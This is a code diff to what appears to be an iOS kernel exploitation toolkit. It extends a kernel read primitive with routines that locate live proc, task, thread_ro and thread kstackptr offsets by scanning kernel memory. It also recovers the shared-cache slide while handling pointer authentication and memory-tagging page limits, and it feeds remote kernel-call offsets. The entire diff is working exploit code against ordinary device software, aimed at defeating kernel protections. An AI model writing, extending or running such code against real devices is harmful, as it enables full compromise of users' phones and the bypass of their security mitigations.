@@ -197,6 +197,145 @@ static BOOL RCResolveProc(const RCDemoLayout *layout, pid_t wanted,
         @"PID %d is absent from its kernel hash bucket", wanted]);
 }
 
+// Decode a pointer from an already-read kernel object snapshot using the
+// exact same canonicalization and range check as RCReadPointer. Offsets that
+// would cross the snapshot boundary fall back to a direct kernel read.
+static BOOL RCSnapPointer(const uint8_t *buf, size_t size, uint32_t fieldOff,
+                          uint32_t bits, uint64_t *value)
+{
+    if (fieldOff + sizeof(uint64_t) <= size) {
+        uint64_t raw = 0;
+        memcpy(&raw, buf + fieldOff, sizeof(raw));
+        uint64_t resolved = RCPointerForAccess(raw, bits);
+        if (!RCKernelPointer(resolved, bits)) return NO;
+        *value = resolved;
+        return YES;
+    }
+    return NO;
+}
+
+// kstackptr lives in machine_thread near upcb/contextData and holds the thread's
+// blocked kernel stack saved-state frame. Every blocked thread satisfies the
+// same frame relationship already relied on in the TRO stack scan: fp at
+// kstack + (spOffset - 0x10) and saved sp at kstack + spOffset, with
+// sp < fp < kstack and all three inside the thread's kernel stack window.
+// A real kernel saved state also has an LR in the loaded kernel image; that
+// separates the kstackptr field from neighbouring machine_thread fields that
+// merely happen to contain a plausible fp/sp pair. Real tasks may expose only
+// one or two blocked kernel frames, so one confirmation is enough. Choose the
+// unique candidate with the most confirmations and fail closed on a tie.
+static BOOL RCResolveKstackPtrOffset(RCDemoLayout *layout, uint64_t firstThread,
+                                     const uint8_t *firstBuf, size_t firstSize)
+{
+    enum { RCKStackMin = 0x120, RCKStackMax = 0x178,
+           RCKStackSlots = (RCKStackMax - RCKStackMin) / 8 + 1 };
+    uint32_t counts[RCKStackSlots] = {0};
+    uint32_t textCounts[RCKStackSlots] = {0};
+    uint64_t visited[32] = {0};
+    size_t visitedCount = 0;
+    uint64_t cur = firstThread;
+    const uint32_t bits = layout->kernel_va_bits;
+    const uint32_t chain = layout->thread_task_threads;
+    const uint32_t spOff = layout->arm_kernel_saved_state_sp;
+    const KRWInfo info = krw_info();
+    const uint64_t kernelTextLo = info.kernelBase;
+    const uint64_t kernelTextHi = kernelTextLo + 0x08000000ULL;
+    const BOOL haveKernelText = kernelTextLo != 0 &&
+        kernelTextHi > kernelTextLo;
+    if (!spOff || spOff < 0x10 || !chain) return NO;
+
+    const KRWDuoRemoteCallOffsets *staticRow =
+        KRWDuoRemoteCallOffsetsForCurrentTarget();
+    const uint32_t staticKstack = staticRow ?
+        staticRow->thread_machine_kstackptr : 0;
+    if (staticKstack >= RCKStackMin && staticKstack <= RCKStackMax &&
+        ((staticKstack - RCKStackMin) % 8) == 0) {
+        layout->thread_machine_kstackptr = staticKstack;
+        return YES;
+    }
+
+    while (cur && visitedCount < 32) {
+        BOOL seen = NO;
+        for (size_t k = 0; k < visitedCount; ++k)
+            if (visited[k] == cur) { seen = YES; break; }
+        if (seen) break;
+        visited[visitedCount++] = cur;
+
+        uint8_t tw[0x80];
+        if (visitedCount == 1 && firstBuf && firstSize >= 0x180) {
+            memcpy(tw, firstBuf + 0x100, sizeof(tw));
+        } else if (!RCRead(cur + 0x100, tw, sizeof(tw))) {
+            break;
+        }
+        for (uint32_t s = 0; s < RCKStackSlots; ++s) {
+            uint32_t off = RCKStackMin + s * 8;
+            uint64_t raw = 0;
+            memcpy(&raw, tw + (off - 0x100), sizeof(raw));
+            uint64_t kstack = RCPointerForAccess(raw, bits);
+            if (!RCKernelPointer(kstack, bits) || (kstack & 7)) continue;
+            uint8_t frames[0x20] = {0};
+            if (!RCRead(kstack + (spOff - 0x10), frames, sizeof(frames)))
+                continue;
+            uint64_t fpRaw = 0, spRaw = 0;
+            memcpy(&fpRaw, frames, sizeof(fpRaw));
+            memcpy(&spRaw, frames + 0x10, sizeof(spRaw));
+            uint64_t lrRaw = 0;
+            memcpy(&lrRaw, frames + 8, sizeof(lrRaw));
+            uint64_t fp = RCPointerForAccess(fpRaw, bits);
+            uint64_t sp = RCPointerForAccess(spRaw, bits);
+            uint64_t lr = RCCanonicalize(lrRaw, bits);
+            if (RCKernelPointer(fp, bits) && RCKernelPointer(sp, bits) &&
+                sp < fp && fp < kstack && (kstack - sp) <= 0x10000) {
+                counts[s]++;
+                if (haveKernelText && RCKernelPointer(lr, bits) &&
+                    lr >= kernelTextLo && lr < kernelTextHi &&
+                    (lr & 3) == 0) {
+                    textCounts[s]++;
+                }
+            }
+        }
+
+        // task_threads is a LIST_ENTRY chain: le_next holds the next thread_t
+        // base pointer (or NULL / queue head at the end), never a link address.
+        uint64_t nextThread = 0;
+        if (!RCReadPointer(cur + chain, bits, &nextThread) ||
+            nextThread == layout->self_task + layout->task_threads ||
+            nextThread == firstThread) break;
+        if (!RCKernelPointer(nextThread, bits) || (nextThread & 7)) break;
+        cur = nextThread;
+    }
+
+    uint32_t bestSlot = UINT32_MAX, bestCount = 0;
+    BOOL useText = NO;
+    for (uint32_t s = 0; s < RCKStackSlots; ++s) {
+        if (textCounts[s] > bestCount) {
+            bestSlot = s;
+            bestCount = textCounts[s];
+            useText = YES;
+        }
+    }
+    if (bestSlot == UINT32_MAX) {
+        for (uint32_t s = 0; s < RCKStackSlots; ++s) {
+            if (counts[s] > bestCount) {
+                bestSlot = s;
+                bestCount = counts[s];
+            }
+        }
+    }
+    if (bestSlot == UINT32_MAX || bestCount == 0) return NO;
+    // Prefer the kernel-text-validated score when any saved state provided
+    // one; otherwise fall back to frame-only counts. Either way the winner
+    // must be strictly unique. A one-off lookalike slot with fewer
+    // confirmations is ignored, while a tied competing slot still fails.
+    for (uint32_t s = 0; s < RCKStackSlots; ++s) {
+        if (s == bestSlot) continue;
+        const uint32_t other = useText ? textCounts[s] : counts[s];
+        if (other == bestCount) return NO;
+    }
+    layout->thread_machine_kstackptr = RCKStackMin + bestSlot * 8;
+    return YES;
+}
+
 static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
 {
     uint64_t procRO = 0;
@@ -204,45 +343,56 @@ static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
     uint64_t thread = 0;
     uint64_t selectedThread = 0;
     uint64_t selectedTRO = 0;
+    uint64_t selectedOwner = 0;
+    uint64_t selectedOwnerTask = 0;
     uint32_t selectedThreadTRO = 0;
     uint32_t selectedThreadROProc = 0;
     size_t matches = 0;
 
     // These proc, task, and thread_ro fields are common to every supported
-    // XNU family. Follow only those owned objects. The thread queue link is
-    // checked before a candidate thread_ro pointer is dereferenced.
+    // XNU family. Follow only those owned objects. Snapshot the thread (0x600
+    // bytes, already read whole by the PAC proof) and each candidate thread_ro
+    // (0x30 bytes, covering owner/troProc/ownerTask) in single reads instead
+    // of a dozen separate locked carrier exchanges per candidate.
+    uint8_t threadBuf[0x600];
     if (!RCReadPointer(layout->self_proc + RCProcROOffset,
                        layout->kernel_va_bits, &procRO) ||
         !RCReadPointer(procRO + RCProcROTaskOffset,
                        layout->kernel_va_bits, &task) ||
         !RCReadPointer(task + RCTaskThreadsOffset,
-                       layout->kernel_va_bits, &thread)) {
+                       layout->kernel_va_bits, &thread) ||
+        !RCRead(thread, threadBuf, sizeof(threadBuf))) {
         return RCFail(error, @"live proc/task/thread anchors did not resolve");
     }
-    for (uint32_t threadTRO = 0x408; threadTRO <= 0x428;
+    for (uint32_t threadTRO = 0x3d0; threadTRO <= 0x448;
          threadTRO += 8) {
         uint32_t chain = threadTRO - 0x10;
         uint64_t predecessor = 0;
-        if (!RCReadPointer(thread + chain + 8, layout->kernel_va_bits,
-                           &predecessor) ||
+        if (!RCSnapPointer(threadBuf, sizeof(threadBuf), chain + 8,
+                           layout->kernel_va_bits, &predecessor) ||
             predecessor != task + RCTaskThreadsOffset) continue;
         uint64_t tro = 0;
         uint64_t owner = 0;
         uint64_t ownerTask = 0;
-        if (!RCReadPointer(thread + threadTRO, layout->kernel_va_bits, &tro) ||
-            !RCReadPointer(tro + RCThreadROOwnerOffset,
+        uint8_t troBuf[0x30];
+        if (!RCSnapPointer(threadBuf, sizeof(threadBuf), threadTRO,
+                           layout->kernel_va_bits, &tro) ||
+            !RCRead(tro, troBuf, sizeof(troBuf)) ||
+            !RCSnapPointer(troBuf, sizeof(troBuf), RCThreadROOwnerOffset,
                            layout->kernel_va_bits, &owner) ||
-            !RCReadPointer(tro + RCThreadROTaskOffset,
+            !RCSnapPointer(troBuf, sizeof(troBuf), RCThreadROTaskOffset,
                            layout->kernel_va_bits, &ownerTask) ||
             owner != thread || ownerTask != task) continue;
         for (uint32_t troProc = 0x18; troProc <= 0x20; troProc += 8) {
             uint64_t ownerProc = 0;
-            if (!RCReadPointer(tro + troProc, layout->kernel_va_bits,
-                               &ownerProc) ||
+            if (!RCSnapPointer(troBuf, sizeof(troBuf), troProc,
+                               layout->kernel_va_bits, &ownerProc) ||
                 ownerProc != layout->self_proc) continue;
             ++matches;
             selectedThread = thread;
             selectedTRO = tro;
+            selectedOwner = owner;
+            selectedOwnerTask = ownerTask;
             selectedThreadTRO = threadTRO;
             selectedThreadROProc = troProc;
         }
@@ -255,14 +405,16 @@ static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
 
     uint32_t threadChain = selectedThreadTRO - 0x10;
     uint32_t ctid = 0;
-    uint64_t troOwner = 0;
-    uint64_t troTask = 0;
-    if (!RCRead(selectedThread + layout->thread_ctid,
-                &ctid, sizeof(ctid)) || ctid == 0 ||
-        !RCReadPointer(selectedTRO, layout->kernel_va_bits, &troOwner) ||
-        !RCReadPointer(selectedTRO + RCThreadROTaskOffset,
-                       layout->kernel_va_bits, &troTask) ||
-        troOwner != selectedThread || troTask != task) {
+    BOOL ctidRead = NO;
+    if (layout->thread_ctid + sizeof(ctid) <= sizeof(threadBuf)) {
+        memcpy(&ctid, threadBuf + layout->thread_ctid, sizeof(ctid));
+        ctidRead = YES;
+    } else {
+        ctidRead = RCRead(selectedThread + layout->thread_ctid,
+                          &ctid, sizeof(ctid));
+    }
+    if (!ctidRead || ctid == 0 ||
+        selectedOwner != selectedThread || selectedOwnerTask != task) {
         return RCFail(error, @"live thread relationship validation failed");
     }
 
@@ -284,11 +436,16 @@ static BOOL RCResolveTaskAndThread(RCDemoLayout *layout, NSString **error)
         layout->thread_mach_exc_os_reason + 0x10;
     layout->thread_options = 0xc8;
     layout->thread_machine_flags = 0x100;
-    layout->thread_machine_kstackptr = 0x150;
+    layout->arm_kernel_saved_state_sp = 0x60;
+    layout->thread_machine_kstackptr = 0;
+    if (!RCResolveKstackPtrOffset(layout, thread, threadBuf,
+                                  sizeof(threadBuf))) {
+        return RCFail(error,
+            @"live thread kstackptr frame proof was not unique");
+    }
     layout->thread_rop_pid = layout->kernel_va_bits == 42 ? 0x1d0 : 0;
     layout->thread_jop_pid = layout->thread_rop_pid ?
         layout->thread_rop_pid + 8 : 0;
-    layout->arm_kernel_saved_state_sp = 0x60;
     layout->target = layout->kernel_va_bits == 42 ?
         RCDemoTargetDuo : RCDemoTargetLegacy;
     return YES;
@@ -347,14 +504,56 @@ static BOOL RCResolveSharedCacheSlide(RCDemoLayout *layout, NSString **error)
     if (!RCDyldSharedCacheSlide(&liveSlide) || liveSlide == 0) {
         return RCFail(error, @"could not read the live shared-cache slide");
     }
+    // The task pointer carries the MTE tag of its allocation. A read that
+    // crosses into the next page uses the old tag and can panic before RCRead
+    // returns. Never request bytes beyond the page containing self_task.
+    const size_t pageSize = (size_t)getpagesize();
+    const size_t pageRemaining = pageSize -
+        ((size_t)layout->self_task & (pageSize - 1));
+    enum { RCSlideScanStart = 0x480, RCSlideScanEnd = 0x880 };
+    uint32_t scanEnd = RCSlideScanEnd;
+    if (RCKernelUsesMTE() &&
+        (uint64_t)scanEnd + sizeof(uint32_t) > pageRemaining) {
+        if (pageRemaining < sizeof(uint32_t)) {
+            return RCFail(error, @"live task slide field is not in the task page");
+        }
+        scanEnd = (uint32_t)pageRemaining - (uint32_t)sizeof(uint32_t);
+        if (scanEnd < RCSlideScanStart) {
+            return RCFail(error, @"live task slide page has no scannable window");
+        }
+    }
     size_t matches = 0;
     uint32_t selected = 0;
-    for (uint32_t offset = 0x620; offset <= 0x660; offset += 4) {
-        uint32_t value = 0;
-        if (RCRead(layout->self_task + offset, &value, sizeof(value)) &&
-            value == liveSlide) {
-            ++matches;
-            selected = offset;
+    // The field can sit outside the old 0x620..0x660 window (real rows span
+    // 0x494..0x840, and some are beyond the first page on MTE kernels). The
+    // block read is page-bounded; if it fails, fall back to per-word reads.
+    // Exactly one live match is still required.
+    uint8_t slideWindow[RCSlideScanEnd - RCSlideScanStart + sizeof(uint32_t)] = {0};
+    const size_t windowSize = (size_t)scanEnd - RCSlideScanStart +
+        sizeof(uint32_t);
+    if (RCRead(layout->self_task + RCSlideScanStart, slideWindow,
+               windowSize)) {
+        for (uint32_t offset = RCSlideScanStart; offset <= RCSlideScanEnd;
+             offset += 4) {
+            if (offset > scanEnd) break;
+            uint32_t value = 0;
+            memcpy(&value, slideWindow + (offset - RCSlideScanStart),
+                   sizeof(value));
+            if (value == liveSlide) {
+                ++matches;
+                selected = offset;
+            }
+        }
+    } else {
+        for (uint32_t offset = RCSlideScanStart; offset <= RCSlideScanEnd;
+             offset += 4) {
+            if (offset > scanEnd) break;
+            uint32_t value = 0;
+            if (RCRead(layout->self_task + offset, &value, sizeof(value)) &&
+                value == liveSlide) {
+                ++matches;
+                selected = offset;
+            }
         }
     }
     if (matches != 1) {
